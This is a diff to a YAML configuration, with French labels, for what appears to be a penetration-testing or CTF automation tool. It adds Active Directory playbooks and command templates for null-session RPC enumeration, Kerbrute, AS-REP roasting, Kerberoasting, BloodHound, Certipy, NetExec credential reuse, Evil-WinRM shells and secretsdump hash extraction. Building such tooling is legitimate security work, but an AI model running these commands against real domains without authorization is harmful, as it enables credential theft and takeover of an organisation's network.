@@ -86,6 +86,50 @@ playbooks:
       - tool: snmpwalk
         when_port: [161]
 
+  - id: active-directory
+    name: Active Directory
+    phase: enum
+    help: Sans compte - rpcclient, kerbrute et AS-REP roasting. Avec un identifiant de l'onglet Identifiants - BloodHound, Kerberoasting, Certipy et ldapdomaindump. Seulement si les ports AD sont ouverts.
+    steps:
+      - tool: rpcclient
+        when_port: [445, 139]
+        options: [users]
+      - tool: rpcclient
+        when_port: [445, 139]
+        options: [dispinfo]
+      - tool: kerbrute-users
+        when: domain
+        when_port: [88]
+      - tool: asrep-roast
+        when: domain
+        when_port: [88]
+      - tool: bloodhound
+        when: [domain, user]
+        when_port: [389, 636, 3268]
+      - tool: kerberoast
+        when: [domain, user]
+        when_port: [88]
+      - tool: certipy-find
+        when: [domain, user]
+        when_port: [389, 636]
+      - tool: ldapdomaindump
+        when: [domain, user]
+        when_port: [389]
+
+  - id: reuse-creds
+    name: Réutiliser les identifiants
+    phase: access
+    help: Teste l'identifiant (valide, sinon pas encore testé) de l'onglet Identifiants sur chaque service ouvert - SMB, WinRM, LDAP, MSSQL, RDP, SSH, FTP.
+    parallel: 4
+    steps:
+      - {tool: nxc-auth, when: user, when_port: [445], options: [smb]}
+      - {tool: nxc-auth, when: user, when_port: [5985, 5986], options: [winrm]}
+      - {tool: nxc-auth, when: user, when_port: [389, 636], options: [ldap]}
+      - {tool: nxc-auth, when: user, when_port: [1433], options: [mssql]}
+      - {tool: nxc-auth, when: user, when_port: [3389], options: [rdp]}
+      - {tool: nxc-auth, when: user, when_port: [22], options: [ssh]}
+      - {tool: nxc-auth, when: user, when_port: [21], options: [ftp]}
+
   - id: exploits-auto
     name: Chercher des exploits
     phase: exploits
@@ -363,7 +407,7 @@ tools:
     help: Liste les partages NFS exportés.
 
   - id: snmpwalk
-    name: SNMP walk (public)
+    name: SNMP walk
     phase: enum
     needs: snmpwalk
     cmd: snmpwalk {options} -c {community} {target}
@@ -373,6 +417,104 @@ tools:
       - {id: v1, label: "SNMP v1", args: "-v1", group: version}
       - {id: fast, label: "Délai court, 1 seul essai (-t 2 -r 1)", args: "-t 2 -r 1"}
       - {id: values, label: "Valeurs seulement (-Oqv)", args: "-Oqv"}
+
+  # ── Active Directory ───────────────────────────────────────────────────────
+  - id: rpcclient
+    name: rpcclient (session nulle)
+    phase: enum
+    needs: rpcclient
+    cmd: rpcclient -U '' -N {target} {options}
+    help: Interroge le RPC Windows sans identifiants. Choisis la requête.
+    options:
+      - {id: users, label: "Utilisateurs du domaine (enumdomusers)", args: "-c enumdomusers", group: cmd, default: true}
+      - {id: groups, label: "Groupes du domaine (enumdomgroups)", args: "-c enumdomgroups", group: cmd}
+      - {id: dispinfo, label: "Utilisateurs avec descriptions (querydispinfo)", args: "-c querydispinfo", group: cmd}
+      - {id: srvinfo, label: "Infos serveur (srvinfo)", args: "-c srvinfo", group: cmd}
+    highlight:
+      - 'user:\[.*\] rid'
+      - 'Desc:'
+
+  - id: kerbrute-users
+    name: Kerbrute userenum
+    phase: enum
+    needs: kerbrute
+    cmd: kerbrute userenum -d {domain} --dc {target} {options} {mode} {wordlist_users}
+    help: Trouve les comptes valides via Kerberos (port 88), sans identifiants et sans verrouiller de compte.
+    options:
+      - {id: downgrade, label: "Forcer RC4, hash AS-REP plus facile à casser (--downgrade)", args: "--downgrade"}
+      - {id: verbose, label: "Afficher aussi les échecs (-v)", args: "-v"}
+    modes:
+      ctf: "-t 50"
+      reel: "--delay 300"
+    highlight:
+      - 'VALID USERNAME'
+      - 'NOT PREAUTH'
+
+  - id: asrep-roast
+    name: AS-REP roasting
+    phase: enum
+    needs: impacket-GetNPUsers
+    cmd: impacket-GetNPUsers {domain}/ -usersfile {wordlist_users} -dc-ip {target} -no-pass {options} -outputfile {out}.hashes
+    help: Comptes sans pré-authentification Kerberos, sans identifiants. Mets dans la liste les utilisateurs trouvés (kerbrute, rpcclient). Hashes dans le dossier du job, à casser avec hashcat -m 18200.
+    options:
+      - {id: hashcat, label: "Format hashcat", args: "-format hashcat", group: fmt, default: true}
+      - {id: john, label: "Format john", args: "-format john", group: fmt}
+    highlight:
+      - '\$krb5asrep\$'
+
+  - id: kerberoast
+    name: Kerberoasting
+    phase: enum
+    needs: impacket-GetUserSPNs
+    cmd: impacket-GetUserSPNs {domain}/{user}:{password} -dc-ip {target} {options} -outputfile {out}.hashes
+    help: Comptes de service (SPN) et leurs tickets TGS, avec un compte du domaine. À casser avec hashcat -m 13100.
+    options:
+      - {id: request, label: "Demander les tickets (-request)", args: "-request", default: true}
+      - {id: stealth, label: "Sans le filtre LDAP servicePrincipalName=* (-stealth)", args: "-stealth"}
+    highlight:
+      - '\$krb5tgs\$'
+      - 'ServicePrincipalName'
+
+  - id: bloodhound
+    name: BloodHound (collecte CE)
+    phase: enum
+    needs: bloodhound-ce-python
+    cmd: bloodhound-ce-python -d {domain} -u {user} -p {password} -ns {target} {options} --zip
+    help: Collecte l'AD pour BloodHound CE avec un compte du domaine. Le zip est dans le dossier du job, à importer dans BloodHound.
+    options:
+      - {id: all, label: "Tout (-c All)", args: "-c All", group: coll, default: true}
+      - {id: default, label: "Collecte par défaut (-c Default)", args: "-c Default", group: coll}
+      - {id: dconly, label: "DC seulement, discret (-c DCOnly)", args: "-c DCOnly", group: coll}
+      - {id: dnstcp, label: "DNS en TCP, via un tunnel (--dns-tcp)", args: "--dns-tcp"}
+    highlight:
+      - 'Found \d+'
+      - 'Compressing'
+      - 'ERROR'
+
+  - id: certipy-find
+    name: Certipy (ADCS)
+    phase: enum
+    needs: certipy-ad
+    cmd: certipy-ad find -u {user}@{domain} -p {password} -dc-ip {target} -stdout {options}
+    help: Cherche les modèles de certificats vulnérables (ESC1 à ESC16) avec un compte du domaine.
+    options:
+      - {id: vulnerable, label: "Seulement les modèles vulnérables (-vulnerable)", args: "-vulnerable", default: true}
+      - {id: enabled, label: "Seulement les modèles activés (-enabled)", args: "-enabled"}
+      - {id: hideadmins, label: "Masquer les droits admin (-hide-admins)", args: "-hide-admins"}
+    highlight:
+      - 'ESC\d+'
+      - '\[!\] Vulnerabilities'
+
+  - id: ldapdomaindump
+    name: ldapdomaindump
+    phase: enum
+    needs: ldapdomaindump
+    cmd: 'ldapdomaindump -u "{domain}\\{user}" -p {password} {options} ldap://{target}'
+    help: Exporte utilisateurs, groupes, ordinateurs et politiques en HTML (dossier du job).
+    options:
+      - {id: htmlonly, label: "HTML seulement (--no-json --no-grep)", args: "--no-json --no-grep"}
+    highlight:
+      - '\[\+\]'
 
   # ── Recherche d'exploits ───────────────────────────────────────────────────
   - id: searchsploit
@@ -439,6 +581,38 @@ tools:
     highlight:
       - 'login:\s+\S+\s+password:'
 
+  - id: nxc-auth
+    name: NetExec (tester un identifiant)
+    phase: access
+    needs: nxc
+    cmd: nxc {options} {target} -u {user} -p {password}
+    help: Teste un identifiant sur un protocole. « Pwn3d! » = admin sur la machine.
+    options:
+      - {id: smb, label: "SMB (445)", args: "smb", group: proto}
+      - {id: winrm, label: "WinRM (5985)", args: "winrm", group: proto, default: true}
+      - {id: ldap, label: "LDAP (389)", args: "ldap", group: proto}
+      - {id: mssql, label: "MSSQL (1433)", args: "mssql", group: proto}
+      - {id: rdp, label: "RDP (3389)", args: "rdp", group: proto}
+      - {id: ssh, label: "SSH (22)", args: "ssh", group: proto}
+      - {id: ftp, label: "FTP (21)", args: "ftp", group: proto}
+      - {id: local, label: "Compte local (--local-auth, SMB/WinRM/MSSQL)", args: "--local-auth"}
+      - {id: continue, label: "Continuer après un succès (--continue-on-success)", args: "--continue-on-success"}
+    highlight:
+      - '\[\+\]'
+      - 'Pwn3d!'
+
+  - id: evil-winrm
+    name: Evil-WinRM
+    phase: access
+    needs: evil-winrm
+    cmd: evil-winrm -i {target} -u {user} -p {password} {options}
+    help: Shell PowerShell via WinRM (5985/5986). Tape tes commandes dans la console du job.
+    options:
+      - {id: ssl, label: "WinRM en HTTPS, port 5986 (-S)", args: "-S"}
+    highlight:
+      - 'Evil-WinRM shell'
+      - 'PS .*>'
+
   # ── Post-exploitation ──────────────────────────────────────────────────────
   - id: serve-peas
     name: Servir linpeas/winpeas
@@ -453,3 +627,17 @@ tools:
     needs: chocoprivesc
     cmd: chocoprivesc -f {peas_file} --verbose
     help: Corrèle une sortie linpeas/winpeas avec GTFOBins et LOLBAS.
+
+  - id: secretsdump
+    name: secretsdump
+    phase: post
+    needs: impacket-secretsdump
+    cmd: impacket-secretsdump {options} {domain}/{user}:{password}@{target}
+    help: Extrait les hashes (SAM, LSA, NTDS) avec un compte admin. Les hashes NTLM s'ajoutent ensuite dans Identifiants.
+    noisy: true
+    options:
+      - {id: ntlm, label: "NTDS, hashes NTLM seulement (-just-dc-ntlm)", args: "-just-dc-ntlm", group: scope}
+      - {id: dc, label: "NTDS complet (-just-dc)", args: "-just-dc", group: scope}
+    highlight:
+      - ':::$'
+      - 'Administrator'
